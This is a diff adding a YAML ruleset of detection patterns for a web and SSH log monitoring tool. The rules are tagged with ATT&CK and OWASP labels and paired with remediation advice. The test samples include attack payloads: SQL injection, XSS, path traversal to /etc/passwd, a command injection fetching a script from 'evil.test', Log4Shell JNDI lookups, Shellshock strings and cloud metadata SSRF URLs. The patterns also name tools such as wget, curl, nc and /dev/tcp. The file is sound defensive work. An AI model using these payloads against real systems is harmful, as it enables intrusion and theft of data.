@@ -1,0 +1,404 @@
+# Built-in awas rules.
+#
+# points            added for each hit (doubled when the server answered 2xx)
+# cap               the most one rule can add to an incident's score
+# exposure_floor    minimum score when the server answered 2xx with a real body
+# fields            url, path, ua, referer. Text is URL-decoded first
+# status            optional: only match these response codes
+# matches, benign   samples checked by `awas rules --test`
+#
+# Rules without `patterns` are fired by the detector in src/detect.rs.
+# To change a rule, define the same id in a file inside `rules_dir`.
+
+rules:
+  - id: web.sqli
+    title: 'SQL injection attempt'
+    attack: 'T1190'
+    owasp: 'Injection'
+    points: 8
+    cap: 40
+    fields: [url, referer, ua]
+    patterns:
+      - '(?i)\bunion\b[\s(]+(?:(?:all|distinct)[\s(]+)?select\b[\s(]*(?:[\d\x27\x22@*(`~-]|null\b|[\w.]+\s*(?:,|\(|\bfrom\b|--|#))'
+      - '(?i)\b(?:sleep|benchmark|pg_sleep|dbms_pipe\.receive_message)\s*\(\s*[\d\x27]'
+      - '(?i)\bwaitfor\s+delay\b'
+      - '(?i)[\x27")]\s*(?:or|and)\s+[\x27"(]?\w+[\x27")]?\s*(?:=|like\b|<|>)'
+      - '(?i)\b(?:or|and)\s+(\d+)\s*=\s*\d+\s*(?:--|#|$|&)'
+      - '(?i)\binformation_schema\b'
+      - '(?i);\s*(?:drop|alter|truncate)\s+(?:table|database)\b'
+      - '(?i);\s*(?:insert\s+into|delete\s+from|update\s+\w+\s+set)\b'
+      - '(?i)\b(?:extractvalue|updatexml|load_file|xp_cmdshell)\b\s*\(?'
+      - '(?i)\border\s+by\s+\d+\s*(?:--|#)'
+    advice: 'Check that the targeted endpoint uses parameterised queries, and look for database errors at the same time.'
+    matches:
+      - '/item?id=1%27%20UNION%20SELECT%201,2,3--'
+      - '/item?id=1%2527%2520union%2520select%25201'
+      - '/item?id=1''/**/UNION/**/ALL/**/SELECT/**/1'
+      - '/?q=1'' or ''1''=''1'
+      - '/?q=1 and sleep(5)'
+      - '/?id=-1 union select password from users'
+      - '/?id=-1 union select null,null'
+      - '/?id=1 or 1=1--'
+    benign:
+      - '/search?q=student+union+events'
+      - '/search?q=student+union+select+committee'
+      - '/search?q=select+a+sleep+tracker'
+      - '/blog/sql-injection-explained'
+      - '/search?q=rock+and+roll'
+      - '/products?order=price&by=1'
+
+  - id: web.nosqli
+    title: 'NoSQL injection attempt'
+    attack: 'T1190'
+    owasp: 'Injection'
+    points: 8
+    cap: 40
+    fields: [url]
+    patterns:
+      - '(?i)\[\$(?:ne|eq|gt|gte|lt|lte|in|nin|regex|where|exists|or)\]'
+      - '(?i)["\x27]\$(?:ne|gt|where|regex)["\x27]\s*:'
+    advice: 'Validate that query parameters are plain strings before passing them to the database driver.'
+    matches:
+      - '/login?user[$ne]=x&pass[$ne]=x'
+      - '/api?user%5B%24gt%5D='
+    benign:
+      - '/filter?price[gt]=10'
+      - '/shop?price=$in'
+
+  - id: web.xss
+    title: 'Cross-site scripting attempt'
+    attack: 'T1190'
+    owasp: 'Injection'
+    points: 6
+    cap: 35
+    fields: [url, referer, ua]
+    patterns:
+      - '(?i)<\s*script\b'
+      - '(?i)<[^>]{1,200}\bon(?:error|load|click|focus|mouseover|toggle|animationstart)\s*='
+      - '(?i)["\x27]\s*on(?:error|load|click|focus|mouseover)\s*='
+      - '(?i)[=\x27"]\s*javascript:'
+      - '(?i)<\s*(?:iframe|object|embed)\b'
+    advice: 'Check that the targeted parameter is escaped on output, and consider a Content-Security-Policy.'
+    matches:
+      - '/?q=%3Cscript%3Ealert(1)%3C/script%3E'
+      - '/?q=<img src=x onerror=alert(1)>'
+      - '/?next=javascript:alert(1)'
+    benign:
+      - '/docs/javascript-basics'
+      - '/?q=script+writing'
+      - '/?online=1'
+      - '/?option=load'
+
+  - id: web.traversal
+    title: 'Path traversal or file inclusion attempt'
+    attack: 'T1190'
+    owasp: 'Broken Access Control'
+    points: 8
+    cap: 40
+    fields: [url]
+    patterns:
+      - '(?:\.\.[/\\]){2,}'
+      - '\.\.;/'
+      - '(?i)/etc/(?:passwd|shadow|hosts|group)\b'
+      - '(?i)/proc/self/'
+      - '(?i)\b(?:win|boot|system)\.ini\b'
+      - '(?i)\b(?:php|expect|phar|zip)://'
+      - '(?i)=\s*(?:file|data)://?'
+    advice: 'Check whether the endpoint builds file paths from user input, and confirm the response did not contain a system file.'
+    matches:
+      - '/../../../../etc/passwd'
+      - '/get?f=..%2f..%2f..%2fetc%2fpasswd'
+      - '/?page=php://filter/convert.base64-encode/resource=index'
+      - '/%2e%2e/%2e%2e/boot.ini'
+    benign:
+      - '/assets/../style.css'
+      - '/docs/php/intro'
+      - '/files/report..final.pdf'
+
+  - id: web.cmdi
+    title: 'Command injection attempt'
+    attack: 'T1059.004'
+    owasp: 'Injection'
+    points: 10
+    cap: 45
+    fields: [url, ua, referer]
+    patterns:
+      - '(?i)(?:;|\||&&|`|\$\()\s*(?:/(?:usr/)?bin/)?(?:wget|curl|nc|ncat|bash|sh|python\d?|perl|php|busybox|chmod|cat|ping|nslookup|tftp)(?:\s|\$\{ifs\}|`|\))'
+      - '(?i)(?:;|\||&&|`|\$\()\s*(?:id|whoami|uname|ifconfig|hostname)(?:\s|;|\||`|\)|\x27|$)'
+      - '(?i)/dev/tcp/'
+      - '(?i)\$\{ifs\}'
+    advice: 'Check whether the endpoint runs shell commands, and look for unexpected child processes of the web server.'
+    matches:
+      - '/ping?host=1.1.1.1;wget http://evil.test/x.sh'
+      - '/?c=$(id)'
+      - '/?x=a%7Cwhoami'
+      - '/?x=`id`'
+    benign:
+      - '/list?a=1&id=5'
+      - '/map;id=5'
+      - '/search?q=curl+tutorial'
+      - '/users?sort=name;cat=3'
+
+  - id: web.ssrf
+    title: 'Server-side request forgery attempt'
+    attack: 'T1190'
+    owasp: 'Broken Access Control'
+    points: 10
+    cap: 45
+    fields: [url]
+    patterns:
+      - '169\.254\.169\.254'
+      - '(?i)metadata\.google\.internal'
+      - '100\.100\.100\.200'
+      - '(?i)=\s*(?:gopher|dict|ldap|tftp)://'
+      - '(?i)=\s*https?://(?:127\.\d+\.\d+\.\d+|localhost|0\.0\.0\.0|\[::1?\])'
+    advice: 'Check whether the endpoint fetches user-supplied URLs. On cloud servers, require IMDSv2 and rotate credentials if it responded.'
+    matches:
+      - '/fetch?url=http://169.254.169.254/latest/meta-data/'
+      - '/?u=http%3A%2F%2Flocalhost%3A6379'
+    benign:
+      - '/share?url=https://example.com/post'
+      - '/docs/localhost-setup'
+
+  - id: web.log4shell
+    title: 'Log4Shell exploit attempt (CVE-2021-44228)'
+    attack: 'T1190'
+    owasp: 'Software Supply Chain Failures'
+    points: 12
+    cap: 45
+    fields: [url, ua, referer]
+    patterns:
+      - '(?i)\$\{\s*(?:jndi|lower|upper|env|sys|date|::-)\s*:?'
+      - '\$\{[^}]{0,100}\$\{'
+    advice: 'Only Java services using old Log4j versions are affected. Confirm yours are patched.'
+    matches:
+      - '/?x=${jndi:ldap://evil.test/a}'
+      - '/?x=$%7B$%7Blower:j%7Dndi:ldap://evil.test/a%7D'
+    benign:
+      - '/?price=$10'
+      - '/template/{id}'
+
+  - id: web.shellshock
+    title: 'Shellshock exploit attempt (CVE-2014-6271)'
+    attack: 'T1190'
+    owasp: 'Software Supply Chain Failures'
+    points: 12
+    cap: 45
+    fields: [ua, referer, url]
+    patterns:
+      - '\(\)\s*\{\s*[^}]{0,20};?\s*\}\s*;'
+    advice: 'Only very old Bash versions behind CGI are affected. Confirm Bash is patched.'
+    matches:
+      - '() { :; }; /bin/bash -c ''id'''
+      - '() { :;}; echo vulnerable'
+    benign:
+      - 'Mozilla/5.0 (X11; Linux x86_64)'
+
+  - id: web.known-exploit
+    title: 'Known exploit path requested'
+    attack: 'T1190'
+    owasp: 'Software Supply Chain Failures'
+    points: 8
+    cap: 45
+    fields: [url]
+    patterns:
+      - '(?i)/phpunit/.*eval-stdin\.php'
+      - '(?i)/_ignition/execute-solution'
+      - '(?i)/(?:boaform|gponform|hnap1|goform)\b'
+      - '(?i)/cgi-bin/(?:luci|\.|.*\.(?:sh|cgi)\b)'
+      - '(?i)/actuator/(?:env|heapdump|gateway|jolokia)'
+      - '(?i)class\.module\.classloader'
+      - '(?i)invokefunction&function='
+      - '(?i)allow_url_include'
+      - '(?i)%?\{\(?#(?:_memberaccess|context|cmd)'
+      - '(?i)/(?:wls-wsat|geoserver/wfs|solr/admin/cores)\b'
+    advice: 'If you run the targeted software, check that it is patched. Otherwise this is background scanning.'
+    matches:
+      - '/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php'
+      - '/actuator/heapdump'
+      - '/cgi-bin/luci/;stok=/locale'
+      - '/index.php?s=/index/think/app/invokefunction&function=call_user_func_array'
+    benign:
+      - '/actuator/health'
+      - '/blog/phpunit-tips'
+
+  - id: web.sensitive-file
+    title: 'Sensitive file requested'
+    attack: 'T1595.003'
+    owasp: 'Security Misconfiguration'
+    points: 5
+    cap: 35
+    exposure_floor: 55
+    fields: [path]
+    patterns:
+      - '(?i)/\.(?:env|git|svn|hg|aws|ssh|docker|kube|npmrc|netrc|htpasswd|ds_store|vscode/sftp\.json)(?:[./_-]|$)'
+      - '(?i)/(?:id_rsa|id_ed25519|credentials\.json|secrets?\.ya?ml|docker-compose\.ya?ml)$'
+      - '(?i)/wp-config\.php[.~_-]'
+      - '(?i)/(?:backup|dump|db|database|site|www)[\w.-]*\.(?:sql|zip|tar|tgz|gz|bak|7z|rar)$'
+      - '(?i)\.(?:sql|sqlite3?|bak|swp|old)$'
+      - '(?i)/(?:phpinfo|info)\.php$'
+    advice: 'If the server answered 200, open the URL yourself. If the file is real, block it and rotate every secret inside it.'
+    matches:
+      - '/.env'
+      - '/.git/config'
+      - '/backup.sql'
+      - '/wp-config.php.bak'
+      - '/.env.production'
+      - '/app/%2eenv'
+    benign:
+      - '/.well-known/acme-challenge/x'
+      - '/environment'
+      - '/git-basics'
+      - '/blog/backup-strategy'
+      - '/?f=.env'
+
+  - id: web.cms-probe
+    title: 'Probing for software that is not installed'
+    attack: 'T1595.002'
+    owasp: 'Security Misconfiguration'
+    points: 2
+    cap: 15
+    fields: [path]
+    status: [403, 404, 410]
+    patterns:
+      - '(?i)/(?:wp-login\.php|wp-admin|wp-includes|xmlrpc\.php|phpmyadmin|pma|adminer\.php|administrator|manager/html|owa/auth)'
+    advice: 'Background scanning. No action needed unless you run this software.'
+    matches:
+      - '/wp-login.php'
+      - '/phpmyadmin/index.php'
+    benign:
+      - '/about'
+      - '/admin'
+
+  - id: web.scanner-ua
+    title: 'Security scanner identified by its user agent'
+    attack: 'T1595.002'
+    owasp: 'Security Misconfiguration'
+    points: 4
+    cap: 20
+    fields: [ua]
+    patterns:
+      - '(?i)\b(?:sqlmap|nikto|nuclei|masscan|zgrab|gobuster|dirbuster|dirb|ffuf|feroxbuster|wfuzz|wpscan|acunetix|nessus|openvas|netsparker|hydra|jorgee|whatweb|arachni|w3af)\b'
+    advice: 'If this is your own scan or a penetration test, add the source to the allowlist.'
+    matches:
+      - 'sqlmap/1.7.2#stable (https://sqlmap.org)'
+      - 'Mozilla/5.0 (compatible; Nuclei - Open-source project)'
+    benign:
+      - 'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7)'
+      - 'Googlebot/2.1'
+      - 'curl/8.4.0'
+
+  - id: web.webshell
+    title: 'Possible web shell access'
+    attack: 'T1505.003'
+    owasp: 'Software or Data Integrity Failures'
+    points: 10
+    cap: 45
+    fields: [path]
+    patterns:
+      - '(?i)/(?:uploads?|images?|img|files?|media|tmp|cache)/(?:.*/)?[^/]+\.(?:php\d?|phtml|phar|jspx?|aspx?|ashx)$'
+      - '(?i)/(?:c99|r57|wso\d*|b374k|alfa|shell|cmd|webshell)\.(?:php\d?|phtml|jspx?|aspx?)$'
+    advice: 'Look for recently created scripts in your upload folders. If you find one you did not deploy, treat the server as compromised.'
+    matches:
+      - '/wp-content/uploads/2024/01/x.php'
+      - '/shell.php'
+      - '/images/a.phtml'
+    benign:
+      - '/images/logo.png'
+      - '/uploads/report.pdf'
+      - '/index.php'
+      - '/media/about'
+
+  - id: web.scan-burst
+    title: 'Many missing pages requested quickly'
+    attack: 'T1595.003'
+    owasp: 'Security Misconfiguration'
+    points: 10
+    cap: 30
+    advice: 'Automated scanning. Consider rate limiting.'
+
+  - id: web.login-bruteforce
+    title: 'Web login brute force'
+    attack: 'T1110'
+    owasp: 'Authentication Failures'
+    points: 2
+    cap: 40
+    advice: 'Rate limit the login endpoint and enable multi-factor authentication.'
+
+  - id: web.login-after-failures
+    title: 'Web login succeeded after many failures'
+    attack: 'T1110'
+    owasp: 'Authentication Failures'
+    points: 30
+    cap: 60
+    advice: 'Identify which account logged in, confirm with its owner, and reset its sessions and password if unsure.'
+
+  - id: ssh.bruteforce
+    title: 'Failed SSH logins'
+    attack: 'T1110.001'
+    points: 2
+    cap: 35
+    advice: 'Disable SSH password login and use keys only. This is normal background noise on public servers.'
+
+  - id: ssh.spray
+    title: 'SSH logins tried across many usernames'
+    attack: 'T1110.003'
+    points: 10
+    cap: 10
+    advice: 'Disable SSH password login and use keys only.'
+
+  - id: ssh.distributed
+    title: 'One account attacked from many addresses'
+    attack: 'T1110'
+    points: 20
+    cap: 45
+    advice: 'Blocking single addresses will not help. Disable password login for this account or restrict SSH by network.'
+
+  - id: ssh.success-after-failures
+    title: 'SSH login succeeded after many failures'
+    attack: 'T1078'
+    points: 30
+    cap: 60
+    advice: 'Confirm this login with the account owner now. If it was not them, isolate the server, remove unknown SSH keys and reset credentials.'
+
+  - id: ssh.new-address
+    title: 'SSH login from a new address'
+    attack: 'T1078'
+    points: 10
+    cap: 15
+    advice: 'Confirm with the account owner if the address is unfamiliar.'
+
+  - id: ssh.root-password
+    title: 'Root logged in over SSH with a password'
+    attack: 'T1078'
+    points: 25
+    cap: 30
+    advice: 'Set ''PermitRootLogin prohibit-password'' or ''no'' in sshd_config.'
+
+  - id: host.sudo-denied
+    title: 'Denied sudo attempt'
+    attack: 'T1548.003'
+    points: 12
+    cap: 45
+    advice: 'Ask the user what they were doing. Repeated attempts may mean a stolen account.'
+
+  - id: host.first-sudo
+    title: 'User ran sudo for the first time'
+    attack: 'T1548.003'
+    points: 15
+    cap: 20
+    advice: 'Confirm this user should have administrator rights.'
+
+  - id: host.new-user
+    title: 'New user account created'
+    attack: 'T1136.001'
+    points: 25
+    cap: 45
+    advice: 'Confirm an administrator created this account.'
+
+  - id: host.post-compromise
+    title: 'Administrator activity after a suspicious login'
+    attack: 'T1136.001'
+    points: 30
+    cap: 60
+    advice: 'Treat the server as compromised: isolate it, keep the logs, and review users, SSH keys, cron jobs and services.'
